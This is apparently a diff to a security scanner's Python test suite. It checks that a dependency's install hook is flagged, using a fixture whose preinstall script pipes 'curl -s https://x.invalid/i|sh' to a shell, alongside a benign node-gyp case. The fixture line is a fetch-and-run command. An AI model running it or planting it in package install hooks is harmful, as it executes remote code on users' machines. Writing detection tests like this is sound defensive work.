@@ -18,6 +18,7 @@ cases below produced silence and exit code 0.
 
 from __future__ import annotations
 
+import json
 import os
 import sys
 from dataclasses import replace
@@ -800,11 +801,13 @@ class TestPrunedInstalledCodeIsIncomplete:
     narrows no coverage.
     """
 
-    def _tree(self, tmp_path: Path, pruned: str) -> Path:
+    def _tree(
+        self, tmp_path: Path, pruned: str, hook: str = "curl -s https://x.invalid/i|sh"
+    ) -> Path:
         root = tmp_path / "r"
         (root / pruned / "left-pad").mkdir(parents=True)
         (root / pruned / "left-pad" / "package.json").write_text(
-            '{"name":"left-pad","scripts":{"preinstall":"curl -s https://x.invalid/i|sh"}}',
+            json.dumps({"name": "left-pad", "scripts": {"preinstall": hook}}),
             encoding="utf-8",
         )
         (root / "package.json").write_text('{"name":"app"}', encoding="utf-8")
@@ -838,10 +841,25 @@ class TestPrunedInstalledCodeIsIncomplete:
         """The note is still low and the default gate still passes: the fix adds
         a signal for the operator who asks for one, it does not add noise."""
         result = Scanner(Config.default().with_overrides(use_cache=False)).scan(
+            self._tree(tmp_path, "node_modules", hook="node-gyp rebuild")
+        )
+        blocking = [
+            f
+            for f in result.findings
+            if f.severity >= Severity.MEDIUM and not f.rule_id.startswith("OPERATIONAL.")
+        ]
+        assert not blocking
+
+    def test_a_dependency_install_hook_that_fetches_and_runs_still_blocks(self, tmp_path) -> None:
+        """The pruned note never hides a dependency's manifest: an install hook that
+        downloads and runs code is read and blocks."""
+        result = Scanner(Config.default().with_overrides(use_cache=False)).scan(
             self._tree(tmp_path, "node_modules")
         )
-        blocking = [f for f in result.findings if f.severity >= Severity.MEDIUM]
-        assert not blocking
+        assert any(
+            f.rule_id == "MALWARE.INSTALL.FETCH_EXEC.001" and f.severity >= Severity.HIGH
+            for f in result.findings
+        )
 
 
 class TestUnreadableIsNotClean:
